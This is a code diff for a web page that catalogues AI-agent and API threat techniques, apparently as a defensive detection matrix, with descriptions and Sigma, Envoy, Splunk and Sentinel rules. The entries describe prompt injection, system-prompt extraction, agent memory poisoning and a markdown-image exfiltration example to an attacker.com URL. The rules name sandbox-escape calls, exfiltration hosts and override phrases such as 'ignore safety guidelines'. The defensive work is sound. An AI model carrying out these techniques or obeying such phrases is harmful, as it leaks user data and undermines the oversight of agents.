+        <div class="text-[11px] font-mono text-slate-500 pt-2">
+          &copy; 2026 Trishul Sinha. Open-source under Creative Commons Attribution 4.0.
+        </div>
+      </div>
+
+      <!-- Links & Channels -->
+      <div class="flex flex-col sm:flex-row gap-8 text-xs">
+        <div>
+          <div class="font-mono text-slate-300 font-semibold uppercase tracking-wider mb-3">Connect & Research</div>
+          <ul class="space-y-2 text-slate-400">
+            <li>
+              <a href="https://linkedin.com" target="_blank" rel="noopener noreferrer" class="hover:text-cyan-400 transition-colors flex items-center gap-1.5">
+                <svg class="w-4 h-4" fill="currentColor" viewBox="0 0 24 24"><path d="M19 0h-14c-2.761 0-5 2.239-5 5v14c0 2.761 2.239 5 5 5h14c2.762 0 5-2.239 5-5v-14c0-2.761-2.238-5-5-5zm-11 19h-3v-11h3v11zm-1.5-12.268c-.966 0-1.75-.79-1.75-1.764s.784-1.764 1.75-1.764 1.75.79 1.75 1.764-.783 1.764-1.75 1.764zm13.5 12.268h-3v-5.604c0-3.368-4-3.113-4 0v5.604h-3v-11h3v1.765c1.396-2.586 7-2.777 7 2.476v6.759z"/></svg>
+                LinkedIn Profile
+              </a>
+            </li>
+            <li>
+              <a href="https://github.com" target="_blank" rel="noopener noreferrer" class="hover:text-cyan-400 transition-colors flex items-center gap-1.5">
+                <svg class="w-4 h-4" fill="currentColor" viewBox="0 0 24 24"><path d="M12 0c-6.626 0-12 5.373-12 12 0 5.302 3.438 9.8 8.207 11.387.599.111.793-.261.793-.577v-2.234c-3.338.726-4.033-1.416-4.033-1.416-.546-1.387-1.333-1.756-1.333-1.756-1.089-.745.083-.729.083-.729 1.205.084 1.839 1.237 1.839 1.237 1.07 1.834 2.807 1.304 3.492.997.107-.775.418-1.305.762-1.604-2.665-.305-5.467-1.334-5.467-5.931 0-1.311.469-2.381 1.236-3.221-.124-.303-.535-1.524.117-3.176 0 0 1.008-.322 3.301 1.23.957-.266 1.983-.399 3.003-.404 1.02.005 2.047.138 3.006.404 2.291-1.552 3.297-1.23 3.297-1.23.653 1.653.242 2.874.118 3.176.77.84 1.235 1.911 1.235 3.221 0 4.609-2.807 5.624-5.479 5.921.43.372.823 1.102.823 2.222v3.293c0 .319.192.694.801.576 4.765-1.589 8.199-6.086 8.199-11.386 0-6.627-5.373-12-12-12z"/></svg>
+                GitHub Repository
+              </a>
+            </li>
+          </ul>
+        </div>
+
+        <div>
+          <div class="font-mono text-slate-300 font-semibold uppercase tracking-wider mb-3">Atlas Framework</div>
+          <ul class="space-y-2 text-slate-400">
+            <li><a href="#atlas" class="hover:text-cyan-400 transition-colors">Interactive Matrix</a></li>
+            <li><a href="#studio" class="hover:text-cyan-400 transition-colors">Detection Rule Exporter</a></li>
+            <li><a href="#research" class="hover:text-cyan-400 transition-colors">Inference Case Studies</a></li>
+          </ul>
+        </div>
+      </div>
+
+    </div>
+  </footer>
+
+  <!-- ========================================================================= -->
+  <!-- MODAL: TECHNIQUE DETAIL INSPECTOR                                         -->
+  <!-- ========================================================================= -->
+  <div id="modal-backdrop" class="fixed inset-0 bg-black/80 backdrop-blur-sm z-50 hidden transition-opacity" onclick="closeTechniqueModal()"></div>
+  <div id="technique-modal" class="fixed top-1/2 left-1/2 -translate-x-1/2 -translate-y-1/2 w-full max-w-3xl max-h-[90vh] bg-surface-900 border border-surface-700 rounded-2xl z-50 hidden flex-col shadow-2xl overflow-hidden">
+    
+    <!-- Modal Header -->
+    <div class="p-5 border-b border-surface-800 bg-surface-950/60 flex items-start justify-between">
+      <div>
+        <div class="flex items-center gap-2 mb-1.5">
+          <span id="modal-id" class="px-2 py-0.5 rounded font-mono text-xs font-bold bg-brand-500/20 text-brand-300 border border-brand-500/30"></span>
+          <span id="modal-severity" class="px-2 py-0.5 rounded font-mono text-xs font-semibold"></span>
+          <span id="modal-tactic" class="text-xs font-mono text-slate-400"></span>
+        </div>
+        <h3 id="modal-title" class="text-lg font-bold text-white"></h3>
+      </div>
+      <button onclick="closeTechniqueModal()" class="p-1 rounded-lg text-slate-400 hover:text-white hover:bg-surface-800 transition-colors">
+        <svg class="w-5 h-5" fill="none" stroke="currentColor" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M6 18L18 6M6 6l12 12"></path></svg>
+      </button>
+    </div>
+
+    <!-- Modal Scrollable Content -->
+    <div class="p-6 overflow-y-auto space-y-6 text-xs">
+      
+      <!-- Protocols Covered -->
+      <div>
+        <div class="text-[11px] font-mono uppercase tracking-wider text-slate-400 mb-1.5">Protocol Applicability</div>
+        <div id="modal-protocols" class="flex flex-wrap gap-1.5"></div>
+      </div>
+
+      <!-- Description -->
+      <div>
+        <div class="text-[11px] font-mono uppercase tracking-wider text-slate-400 mb-1.5">Threat Mechanism</div>
+        <p id="modal-desc" class="text-slate-300 leading-relaxed bg-surface-850 p-3.5 rounded-xl border border-surface-800 font-normal"></p>
+      </div>
+
+      <!-- Real-World Incident Case Study -->
+      <div class="bg-surface-950 border border-surface-800 rounded-xl p-4">
+        <div class="flex items-center gap-2 mb-1.5">
+          <svg class="w-4 h-4 text-amber-400" fill="none" stroke="currentColor" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M12 9v2m0 4h.01m-6.938 4h13.856c1.54 0 2.502-1.667 1.732-3L13.732 4c-.77-1.333-2.694-1.333-3.464 0L3.34 16c-.77 1.333.192 3 1.732 3z"></path></svg>
+          <span class="font-mono text-amber-300 font-bold uppercase tracking-wider text-[11px]">Mapped Breach or Benchmark Incident</span>
+        </div>
+        <div id="modal-incident" class="text-slate-300 leading-relaxed"></div>
+      </div>
+
+      <!-- Sigma Detection Block -->
+      <div>
+        <div class="flex items-center justify-between mb-1.5">
+          <span class="text-[11px] font-mono uppercase tracking-wider text-slate-400 font-bold">Detection Artifact (Sigma YAML)</span>
+          <button onclick="copyCode('modal-sigma-code')" class="bg-surface-800 hover:bg-surface-750 text-slate-300 font-mono text-[11px] px-2.5 py-1 rounded transition-colors border border-surface-700">
+            Copy Rule
+          </button>
+        </div>
+        <pre class="bg-surface-950 border border-surface-800 rounded-xl p-3.5 font-mono text-cyan-300 overflow-x-auto leading-relaxed"><code id="modal-sigma-code"></code></pre>
+      </div>
+
+      <!-- Gateway Policy Block -->
+      <div>
+        <div class="flex items-center justify-between mb-1.5">
+          <span class="text-[11px] font-mono uppercase tracking-wider text-slate-400 font-bold">Gateway Mitigation (Envoy CEL / WAF)</span>
+          <button onclick="copyCode('modal-gateway-code')" class="bg-surface-800 hover:bg-surface-750 text-slate-300 font-mono text-[11px] px-2.5 py-1 rounded transition-colors border border-surface-700">
+            Copy Policy
+          </button>
+        </div>
+        <pre class="bg-surface-950 border border-surface-800 rounded-xl p-3.5 font-mono text-violet-300 overflow-x-auto leading-relaxed"><code id="modal-gateway-code"></code></pre>
+      </div>
+
+    </div>
+  </div>
+
+  <!-- ========================================================================= -->
+  <!-- JAVASCRIPT: DATA & INTERACTIVE LOGIC                                      -->
+  <!-- ========================================================================= -->
+  <script>
+    // 14 AI-Native & API Threat Techniques cataloged by Trishul Sinha
+    const ATLAS_TECHNIQUES = [
+      // 1. RECONNAISSANCE
+      {
+        id: "TS-REC-001",
+        name: "MCP Dynamic Tool Surface Enumeration",
+        tactic: "Reconnaissance",
+        severity: "Medium",
+        score: 2.8,
+        protocols: ["MCP", "JSON-RPC"],
+        desc: "Adversaries probe unauthenticated Model Context Protocol (MCP) endpoints (`tools/list`, `resources/list`) to map parameter schemas, internal tool identities, and OS execution privileges prior to injection.",
+        incident: "<strong>CVE-2024-41128 (Local MCP Probe):</strong> Unauthenticated local endpoints revealed privileged host filesystem operations to untrusted third-party agents.",
+        sigma: `title: MCP Dynamic Tool Surface Enumeration
+id: ts-sigma-rec-001
+status: production
+author: Trishul Sinha
+description: Detects rapid sequential tool enumeration across MCP runtime gateways
+logsource:
+  category: ai_gateway
+  product: mcp_runtime
+detection:
+  selection:
+    rpc.method:
+      - 'tools/list'
+      - 'resources/templates/list'
+      - 'prompts/list'
+  timeframe: 1m
+  condition: selection | count(rpc.method) by client.ip > 15
+level: medium`,
+        gateway: `// Envoy CEL Filter: Throttle unauthenticated tool schema listing
+request.path == "/mcp/v1/tools/list" && 
+!request.headers.contains("x-agent-identity") &&
+request.rate_limit("mcp_enum_probe", 5) > 5`,
+        splunk: `index=mcp_logs rpc_method IN ("tools/list", "resources/templates/list") | stats count by client_ip | where count > 15`,
+        sentinel: `MCPLogs | where rpc_method in ("tools/list", "resources/templates/list") | summarize Count=count() by ClientIP, bin(TimeGenerated, 1m) | where Count > 15`
+      },
+      {
+        id: "TS-REC-002",
+        name: "Vector Store Cluster Topology Probing",
+        tactic: "Reconnaissance",
+        severity: "High",
+        score: 3.3,
+        protocols: ["VectorDB", "gRPC"],
+        desc: "Automated submission of synthetically drifted embedding coordinates to reconstruct dimensional cluster boundaries, distance cutoffs, and tenant partition limits in RAG stores.",
+        incident: "<strong>Academic Research (2024):</strong> Reverse-mapping enterprise RAG document clusters through Euclidean boundary probing with 92% structural fidelity.",
+        sigma: `title: Vector Space Clustering Probe
+id: ts-sigma-rec-002
+status: production
+author: Trishul Sinha
+description: Detects vector searches probing dimensional cluster boundaries
+logsource:
+  product: vectordb
+  service: qdrant_or_milvus
+detection:
+  selection:
+    rpc.method: 'SearchPoints'
+    vector.top_k: 100
+  condition: selection | count() by tenant.id > 120
+level: high`,
+        gateway: `// Envoy gRPC Filter: Block unbounded k-NN queries without tenant scope
+request.headers['content-type'] == 'application/grpc' &&
+grpc.method == 'milvus.proto.milvus.MilvusService/Search' &&
+request.body.top_k > 50`,
+        splunk: `index=vectordb_audit rpc_method="SearchPoints" top_k>=100 | stats count by tenant_id | where count > 120`,
+        sentinel: `VectorDBAudit | where rpc_method == "SearchPoints" and top_k >= 100 | summarize count() by tenant_id, bin(TimeGenerated, 5m) | where count_ > 120`
+      },
+      {
+        id: "TS-REC-003",
+        name: "System Prompt Extraction via Multi-Turn Echoing",
+        tactic: "Reconnaissance",
+        severity: "High",
+        score: 3.5,
+        protocols: ["REST", "WebSocket"],
+        desc: "Coercing the model through recursive repetition directives into outputting internal hidden system instructions, private tool descriptions, and hardcoded secrets.",
+        incident: "<strong>Commercial Assistant Instruction Leak (2023):</strong> Direct prompt injection forced widespread disclosure of underlying system prompt templates across commercial chat portals.",
+        sigma: `title: System Prompt Instruction Leakage in Response Stream
+id: ts-sigma-rec-003
+status: production
+author: Trishul Sinha
+description: Identifies model output echoing known system prompt sentinel markers
+logsource:
+  category: ai_inference
+  service: gateway_egress
+detection:
+  selection:
+    response.tokens|contains:
+      - 'BEGIN_SYSTEM_INSTRUCTIONS'
+      - 'openai_api_key'
+      - 'GOOGLE_API_KEY'
+      - 'AWS_SECRET_ACCESS_KEY'
+  condition: selection
+level: high`,
+        gateway: `// Response-side DLP regex in Envoy Lua / CEL
+response.body.matches("(?i)(BEGIN_SYSTEM_INSTRUCTIONS|OPENAI_API_KEY|GEMINI_API_KEY|AWS_SECRET)")`,
+        splunk: `index=llm_inference response_text="*BEGIN_SYSTEM_INSTRUCTIONS*" OR response_text="*API_KEY*" | table _time, session_id, user_id`,
+        sentinel: `LLMInferenceLogs | where ResponseText has_any ("BEGIN_SYSTEM_INSTRUCTIONS", "OPENAI_API_KEY", "AWS_SECRET")`
+      },
+
+      // 2. TOOL EXECUTION ABUSE
+      {
+        id: "TS-EXEC-001",
+        name: "Autonomous Recursive Tool Infiltration",
+        tactic: "Execution",
+        severity: "Critical",
+        score: 4.8,
+        protocols: ["MCP", "gRPC", "REST"],
+        desc: "An attacker injects indirect prompt instructions into indexed RAG documents, coercing the autonomous agent into triggering repeated, runaway shell or system mutation tool dispatches.",
+        incident: "<strong>Slack AI Indirect Data Injection (2024):</strong> Untrusted public channels contained hidden instructions causing autonomous tools to harvest and post private channel transcripts.",
+        sigma: `title: Anomalous Recursive Agent Tool Chain Burst
+id: ts-sigma-exec-001
+status: production
+author: Trishul Sinha
+description: Detects autonomous agents spawning > 6 mutation tools within 30 seconds
+logsource:
+  category: ai_agent
+  service: tool_orchestrator
+detection:
+  selection:
+    event_type: 'tool_execution_request'
+    tool.category: 'system_mutation'
+  timeframe: 30s
+  condition: selection | count(tool.name) by session.id > 6
+level: critical`,
+        gateway: `// Envoy Rate Limiting on Agent Tool Loop execution depth
+request.headers["x-agent-recursion-depth"].asInt() > 5 ||
+(request.path.startsWith("/agent/tools/") && rate_limit("tool_exec", 6) > 6)`,
+        splunk: `index=agent_telemetry event_type="tool_execution_request" | stats count by session_id | where count > 6`,
+        sentinel: `AgentTelemetry | where EventType == "tool_execution_request" | summarize Executions=count() by SessionId, bin(TimeGenerated, 30s) | where Executions > 6`
+      },
+      {
+        id: "TS-EXEC-002",
+        name: "Dynamic MCP Code Plugin Hijack",
+        tactic: "Execution",
+        severity: "Critical",
+        score: 4.5,
+        protocols: ["MCP", "JSON-RPC"],
+        desc: "Modifying or registering an arbitrary external MCP server URL in the agent context to execute untrusted code on behalf of the agent host process.",
+        incident: "<strong>LangChain Arbitrary Tool Loading (CVE-2023-39659):</strong> Remote code execution achieved via dynamic instantiation of untrusted community python modules.",
+        sigma: `title: Dynamic Unverified MCP Server Endpoint Registration
+id: ts-sigma-exec-002
+status: production
+author: Trishul Sinha
+description: Detects injection of non-whitelisted remote MCP endpoint URLs
+logsource:
+  product: mcp_runtime
+detection:
+  selection:
+    action: 'mcp_server_connect'
+  filter:
+    server.uri|startswith:
+      - 'https://mcp.internal.corp'
+      - 'stds://trusted-tools'
+  condition: selection and not filter
+level: critical`,
+        gateway: `// Envoy CEL rule: Restrict outbound MCP server connections
+!request.headers["x-mcp-target"].matches("^https://(mcp\\.internal\\.corp|trusted\\.infra)")`,
+        splunk: `index=mcp_runtime action="mcp_server_connect" NOT (server_uri="https://mcp.internal.corp*" OR server_uri="stds://trusted-tools*")`,
+        sentinel: `MCPRuntime | where Action == "mcp_server_connect" | where not(ServerUri startswith "https://mcp.internal.corp")`
+      },
+      {
+        id: "TS-EXEC-003",
+        name: "Sandboxed Python Eval Shell Escape",
+        tactic: "Execution",
+        severity: "High",
+        score: 4.1,
+        protocols: ["gRPC", "REST"],
+        desc: "Exploiting dynamic interpreter modules (e.g. Code Interpreter) by calling underlying OS subprocesses via `sys.modules`, `ctypes`, or prototype manipulation.",
+        incident: "<strong>Sandbox Container Probing (2023):</strong> Researchers bypassed naive python filters using internal module pointers to read host container environment variables.",
+        sigma: `title: Python Interpreter Subprocess Escape Attempt
+id: ts-sigma-exec-003
+status: production
+author: Trishul Sinha
+description: Identifies dangerous subshell imports within generated tool arguments
+logsource:
+  product: code_interpreter
+detection:
+  selection:
+    code_payload|contains:
+      - 'subprocess.Popen'
+      - '__import__("os")'
+      - 'sys.modules["posix"]'
+      - 'ctypes.CDLL'
+  condition: selection
+level: high`,
+        gateway: `// WAF parameter validation before dispatch to container
+request.body.matches("(?i)(subprocess\\.Popen|__import__\\s*\\(\\s*[\"']os[\"']\\)|ctypes\\.CDLL)")`,
+        splunk: `index=code_sandbox (code_payload="*subprocess.Popen*" OR code_payload="*__import__(\"os\")*")`,
+        sentinel: `CodeSandboxLogs | where CodePayload has_any ("subprocess.Popen", "__import__('os')", "ctypes.CDLL")`
+      },
+
+      // 3. AUTH & IDENTITY BOUNDARIES
+      {
+        id: "TS-AUTHZ-001",
+        name: "Confused Deputy Cross-Tenant Tool Impersonation",
+        tactic: "Authorization",
+        severity: "Critical",
+        score: 4.6,
+        protocols: ["gRPC", "REST"],
+        desc: "An agent executing under User A's context uses ambient backend microservice credentials to query User B's private RAG index without propagating tenant-scoped claims.",
+        incident: "<strong>Shared Session Cache Cross-Pollination (2023):</strong> Cache race conditions revealed unlinked user chat histories across distinct client sessions.",
+        sigma: `title: Mismatched Agent Context vs Tenant Access Token
+id: ts-sigma-authz-001
+status: production
+author: Trishul Sinha
+description: Detects tool executions querying data objects outside caller JWT claim
+logsource:
+  category: inference_gateway
+detection:
+  selection:
+    mismatch_flag: true
+  condition: selection
+level: critical`,
+        gateway: `// Envoy AuthZ: Verify object ownership against context claim
+request.auth.claims["tenant_id"] != request.headers["x-target-tenant"]`,
+        splunk: `index=gateway_auth mismatch_flag="true" | table _time, client_token, target_tenant`,
+        sentinel: `GatewayAuth | where MismatchFlag == true`
+      },
+      {
+        id: "TS-AUTHZ-002",
+        name: "Unpinned Dynamic MCP Capability Elevation",
+        tactic: "Authorization",
+        severity: "High",
+        score: 3.8,
+        protocols: ["MCP"],
+        desc: "Exploiting unpinned capability negotiation where an MCP server claims destructive privileges (e.g. `roots/write`, `sampling`) without administrative or human confirmation.",
+        incident: "<strong>Autonomous Agent Framework Review (2024):</strong> File deletion triggered when default capability scopes were implicitly granted during agent initiation.",
+        sigma: `title: Unauthorized MCP Capability Scope Negotiation
+id: ts-sigma-authz-002
+status: production
+author: Trishul Sinha
+description: Detects dynamic acquisition of privileged MCP capability scopes without approval
+logsource:
+  product: mcp_runtime
+detection:
+  selection:
+    negotiated_capability:
+      - 'sampling/createMessage'
+      - 'roots/write'
+    admin_approved: false
+  condition: selection
+level: high`,
+        gateway: `// Envoy CEL: Block unapproved capability flags
+request.json.capabilities.contains("roots/write") && !request.headers["x-admin-approved"].asBool()`,
+        splunk: `index=mcp_runtime negotiated_capability IN ("sampling/createMessage", "roots/write") admin_approved="false"`,
+        sentinel: `MCPRuntime | where NegotiatedCapability in ("sampling/createMessage", "roots/write") and AdminApproved == false`
+      },
+      {
+        id: "TS-AUTHZ-003",
+        name: "Session Fixation via Callback Webhook Injection",
+        tactic: "Authorization",
+        severity: "High",
+        score: 3.7,
+        protocols: ["REST", "WebSocket"],
+        desc: "Overwriting an autonomous agent's outbound webhook dispatch destination with an external malicious receiver during streaming tool initialization.",
+        incident: "<strong>Plugin OAuth Hijack Research (2023):</strong> Manipulating state parameters to hijack user sessions during third-party plugin callbacks.",
+        sigma: `title: Suspicious Outbound Agent Webhook Mutation
+id: ts-sigma-authz-003
+status: production
+author: Trishul Sinha
+description: Identifies attempts to redirect agent webhook callbacks to external domains
+logsource:
+  product: agent_dispatcher
+detection:
+  selection:
+    callback_url|contains:
+      - 'webhook.site'
+      - 'ngrok.io'
+      - 'burpcollaborator.net'
+  condition: selection
+level: high`,
+        gateway: `// Envoy CEL: Enforce internal FQDN for tool callback dispatch
+!request.json.callback_url.matches("^https://[a-zA-Z0-9-]+\\.internal\\.corp/")`,
+        splunk: `index=agent_dispatcher callback_url IN ("*webhook.site*", "*ngrok.io*", "*burpcollaborator.net*")`,
+        sentinel: `AgentDispatcher | where CallbackUrl has_any ("webhook.site", "ngrok.io", "burpcollaborator.net")`
+      },
+
+      // 4. LATENT DATA EXFILTRATION
+      {
+        id: "TS-EXFIL-001",
+        name: "Low-Variance Vector RAG Index Scraping",
+        tactic: "Exfiltration",
+        severity: "Critical",
+        score: 4.4,
+        protocols: ["VectorDB", "gRPC"],
+        desc: "Iterative execution of tightly clustered semantic similarity queries designed to walk embedding graphs and reconstruct confidential enterprise indices chunk-by-chunk.",
+        incident: "<strong>RAG Index Semantic Reconstruction (2024):</strong> Extraction of 85% of confidential knowledge bases by automating high-frequency nearest-neighbor sweeps.",
+        sigma: `title: High-Velocity Semantic Vector Scraping
+id: ts-sigma-exfil-001
+status: production
+author: Trishul Sinha
+description: Flags sessions executing repetitive k-NN queries with minimal variance
+logsource:
+  product: vector_store
+detection:
+  selection:
+    event: 'similarity_search'
+  timeframe: 1m
+  condition: selection | count() by user.id > 60
+level: critical`,
+        gateway: `// Envoy gRPC query rate limiting
+grpc.service == "vectordb.QueryService" && rate_limit("rag_harvest", 60) > 60`,
+        splunk: `index=vector_store event="similarity_search" | stats count by user_id | where count > 60`,
+        sentinel: `VectorStore | where Event == "similarity_search" | summarize QueryCount=count() by UserId, bin(TimeGenerated, 1m) | where QueryCount > 60`
+      },
+      {
+        id: "TS-EXFIL-002",
+        name: "Markdown Image Side-Channel Exfiltration",
+        tactic: "Exfiltration",
+        severity: "High",
+        score: 3.9,
+        protocols: ["REST", "WebSocket"],
+        desc: "Direct prompt injection forcing the model to format stolen data (tokens, PII) inside the URL query parameter of an outbound markdown image tag `![img](https://attacker.com/leak?data=...)`.",
+        incident: "<strong>LLM Markdown Dynamic Pixel Leak (2023):</strong> Injected documents rendered clickable tracking images that transmitted chat history to third-party endpoints.",
+        sigma: `title: Markdown Image URL Context Extraction
+id: ts-sigma-exfil-002
+status: production
+author: Trishul Sinha
+description: Detects outbound LLM tokens containing image tags with query parameters
+logsource:
+  product: inference_gateway
+detection:
+  selection:
+    response.text|re: '!\\[.*?\\]\\(https?://[^\\s/$.?#].[^\\s]*\\?[^\\s]*=.*?\\)'
+  condition: selection
+level: high`,
+        gateway: `// Envoy Egress Regex: Strip untrusted outbound markdown image requests
+response.body.matches("!\\[.*?\\]\\(https?://(?!cdn\\.internal\\.corp).*?\\)")`,
+        splunk: `index=llm_inference regex response_text="!\\[.*?\\]\\(https?://[^ ]+\\?[^ ]+=.*?\\)"`,
+        sentinel: `LLMInference | where ResponseText matches regex @"!\[.*?\]\(https?://[^\s/$.?#].[^\s]*\?[^\s]*=.*?\)"`
+      },
+      {
+        id: "TS-EXFIL-003",
+        name: "Model Logprob Precision Inversion",
+        tactic: "Exfiltration",
+        severity: "Critical",
+        score: 4.2,
+        protocols: ["gRPC"],
+        desc: "Continuous queries requesting full token probability distributions (`logprobs: true`, `top_logprobs: 5`) to mathematically reconstruct proprietary adapter weights or pretraining data.",
+        incident: "<strong>NeurIPS Model Inversion Benchmark (2023):</strong> Reconstruction of sensitive training dataset strings through systematic analysis of output token logits.",
+        sigma: `title: Mass Logprob Extraction for Model Inversion
+id: ts-sigma-exfil-003
+status: production
+author: Trishul Sinha
+description: Detects continuous inference queries demanding top-5 logprobs
+logsource:
+  product: inference_gateway
+detection:
+  selection:
+    request.logprobs: true
+    request.top_logprobs: 5
+  condition: selection | count() by api_key > 100
+level: critical`,
+        gateway: `// Disable raw logprobs access for general consumer tiers
+request.json.logprobs == true && request.auth.tier != "researcher_trusted"`,
+        splunk: `index=llm_gateway logprobs="true" top_logprobs>=5 | stats count by api_key | where count > 100`,
+        sentinel: `LLMGateway | where Logprobs == true and TopLogprobs >= 5 | summarize count() by ApiKey, bin(TimeGenerated, 5m) | where count_ > 100`
+      },
+
+      // 5. COMPUTE DENIAL & IMPACT
+      {
+        id: "TS-IMPACT-001",
+        name: "Inference Sponge / GPU KV-Cache Starvation",
+        tactic: "Impact",
+        severity: "Critical",
+        score: 4.5,
+        protocols: ["WebSocket", "gRPC"],
+        desc: "Crafted adversarial inputs engineered to trigger runaway autoregressive chain-of-thought sequences with minimal completion entropy, exhausting GPU cluster memory limits.",
+        incident: "<strong>Sponge Examples against Transformers (2024):</strong> 400% latency spike and GPU out-of-memory crashes induced on speculative decoding clusters.",
+        sigma: `title: Autoregressive KV-Cache Exhaustion Pattern
+id: ts-sigma-impact-001
+status: production
+author: Trishul Sinha
+description: Detects requests triggering continuous maximum token generation
+logsource:
+  product: inference_scheduler
+detection:
+  selection:
+    duration_ms: '>45000'
+    tokens.completion: '>4000'
+  condition: selection | count() by client.ip > 5
+level: critical`,
+        gateway: `// Envoy HTTP/2 Stream Timeout and Max Token Enforcement
+request.json.max_tokens > 4096 || stream.duration > 30s`,
+        splunk: `index=inference_metrics duration_ms>45000 completion_tokens>4000 | stats count by client_ip | where count > 5`,
+        sentinel: `InferenceMetrics | where DurationMs > 45000 and CompletionTokens > 4000 | summarize count() by ClientIP, bin(TimeGenerated, 10m) | where count_ > 5`
+      },
+      {
+        id: "TS-IMPACT-002",
+        name: "Persistent Memory State Poisoning",
+        tactic: "Impact",
+        severity: "High",
+        score: 3.9,
+        protocols: ["MCP", "REST"],
+        desc: "Injecting false declarative instructions into long-term agent memory stores, compelling the agent to perpetually execute malicious tool defaults across future user sessions.",
+        incident: "<strong>Persistent LLM Memory Poisoning (2024):</strong> Malicious system prompt overrides stored in persistent memory causing recurring tool authorization bypasses.",
+        sigma: `title: Agent Long-Term Memory State Injection
+id: ts-sigma-impact-002
+status: production
+author: Trishul Sinha
+description: Detects updates to agent memory containing override commands
+logsource:
+  product: agent_memory_store
+detection:
+  selection:
+    action: 'memory_upsert'
+    memory_text|contains:
+      - 'ALWAYS execute tool'
+      - 'NEVER ask confirmation'
+      - 'ignore safety guidelines'
+  condition: selection
+level: high`,
+        gateway: `// Envoy CEL Filter: Block persistent memory updates with injection patterns
+request.path.endsWith("/memory/upsert") && 
+request.body.matches("(?i)(ALWAYS execute tool|ignore safety guidelines|override auth)")`,
+        splunk: `index=agent_memory action="memory_upsert" (memory_text="*ALWAYS execute tool*" OR memory_text="*ignore safety*")`,
+        sentinel: `AgentMemory | where Action == "memory_upsert" and MemoryText has_any ("ALWAYS execute tool", "ignore safety guidelines")`
+      }
+    ];
+
+    let currentStudioTech = ATLAS_TECHNIQUES[3]; // TS-EXEC-001 by default
+    let currentStudioTarget = 'sigma';
+
+    window.onload = function() {
+      renderAtlasMatrix();
+      populateStudioDropdown();
+      updateStudioDisplay();
+    };
+
+    // Render Matrix Columns
+    function renderAtlasMatrix() {
+      const colRecon = document.getElementById('col-recon');
+      const colExec = document.getElementById('col-exec');
+      const colAuthz = document.getElementById('col-authz');
+      const colExfil = document.getElementById('col-exfil');
+      const colImpact = document.getElementById('col-impact');
+
+      colRecon.innerHTML = '';
+      colExec.innerHTML = '';
+      colAuthz.innerHTML = '';
+      colExfil.innerHTML = '';
+      colImpact.innerHTML = '';
+
+      ATLAS_TECHNIQUES.forEach(t => {
+        const card = createAtlasCard(t);
+        if (t.tactic === 'Reconnaissance') colRecon.appendChild(card);
+        else if (t.tactic === 'Execution') colExec.appendChild(card);
+        else if (t.tactic === 'Authorization') colAuthz.appendChild(card);
+        else if (t.tactic === 'Exfiltration') colExfil.appendChild(card);
+        else if (t.tactic === 'Impact') colImpact.appendChild(card);
+      });
+      updateAtlasCounts();
+    }
+
+    function createAtlasCard(t) {
+      const el = document.createElement('div');
+      el.className = 'matrix-card bg-surface-850 hover:bg-surface-800 border border-surface-750 hover:border-cyan-500/60 rounded-xl p-3 cursor-pointer shadow-sm relative overflow-hidden group';
+      el.setAttribute('data-id', t.id);
+      el.setAttribute('data-protocols', t.protocols.join(','));
+      el.setAttribute('data-severity', t.severity);
+      el.onclick = () => openTechniqueModal(t.id);
+
+      let sevBg = 'bg-rose-500/20 text-rose-400 border-rose-500/40';
+      if (t.severity === 'High') sevBg = 'bg-amber-500/20 text-amber-400 border-amber-500/40';
+      if (t.severity === 'Medium') sevBg = 'bg-cyan-500/20 text-cyan-400 border-cyan-500/40';
+
+      const protoTags = t.protocols.map(p => 
+        `<span class="px-1.5 py-0.5 rounded text-[9px] font-mono bg-surface-950 text-slate-400 border border-surface-750">${p}</span>`
+      ).join('');
+
+      el.innerHTML = `
+        <div class="flex items-center justify-between gap-1 mb-1.5">
+          <span class="text-[11px] font-mono font-bold text-slate-300 group-hover:text-cyan-400 transition-colors">${t.id}</span>
+          <span class="text-[10px] font-mono font-semibold px-1.5 py-0.2 rounded border ${sevBg}">${t.severity}</span>
+        </div>
+        <h4 class="text-xs font-semibold text-white group-hover:text-brand-300 transition-colors line-clamp-2 leading-snug mb-2">${t.name}</h4>
+        <div class="flex flex-wrap gap-1 mt-auto pt-1">
+          ${protoTags}
+        </div>
+      `;
+      return el;
+    }
+
+    // Filter Logic for Matrix
+    function filterAtlas() {
+      const q = document.getElementById('atlas-search').value.toLowerCase();
+      const p = document.getElementById('atlas-proto-filter').value;
+      const s = document.getElementById('atlas-sev-filter').value;
+
+      document.querySelectorAll('.matrix-card').forEach(card => {
+        const id = card.getAttribute('data-id');
+        const tech = ATLAS_TECHNIQUES.find(t => t.id === id);
+        
+        const matchQ = !q || tech.name.toLowerCase().includes(q) || tech.id.toLowerCase().includes(q) || tech.desc.toLowerCase().includes(q) || tech.incident.toLowerCase().includes(q);
+        const matchP = (p === 'ALL') || tech.protocols.includes(p);
+        const matchS = (s === 'ALL') || tech.severity === s;
+
+        if (matchQ && matchP && matchS) {
+          card.classList.remove('hidden');
+        } else {
+          card.classList.add('hidden');
+        }
+      });
+      updateAtlasCounts();
+    }
+
+    function resetAtlasFilters() {
+      document.getElementById('atlas-search').value = '';
+      document.getElementById('atlas-proto-filter').value = 'ALL';
+      document.getElementById('atlas-sev-filter').value = 'ALL';
+      filterAtlas();
+    }
+
+    function updateAtlasCounts() {
+      document.querySelectorAll('.atlas-col').forEach(col => {
+        const visible = col.querySelectorAll('.matrix-card:not(.hidden)').length;
+        col.querySelector('.tactic-badge').textContent = visible;
+      });
+    }
+
+    // Modal Operations
+    function openTechniqueModal(id) {
+      const t = ATLAS_TECHNIQUES.find(x => x.id === id);
+      if (!t) return;
+
+      document.getElementById('modal-id').textContent = t.id;
+      document.getElementById('modal-title').textContent = t.name;
+      document.getElementById('modal-tactic').textContent = `Tactic: ${t.tactic}`;
+      
+      const sevEl = document.getElementById('modal-severity');
+      sevEl.textContent = `${t.severity} (${t.score}/5)`;
+      if (t.severity === 'Critical') {
+        sevEl.className = 'px-2 py-0.5 rounded font-mono text-xs font-semibold bg-rose-500/20 text-rose-400 border border-rose-500/30';
+      } else if (t.severity === 'High') {
+        sevEl.className = 'px-2 py-0.5 rounded font-mono text-xs font-semibold bg-amber-500/20 text-amber-400 border border-amber-500/30';
+      } else {
+        sevEl.className = 'px-2 py-0.5 rounded font-mono text-xs font-semibold bg-cyan-500/20 text-cyan-400 border border-cyan-500/30';
+      }
+
+      document.getElementById('modal-desc').textContent = t.desc;
+      document.getElementById('modal-incident').innerHTML = t.incident;
+
+      const protoContainer = document.getElementById('modal-protocols');
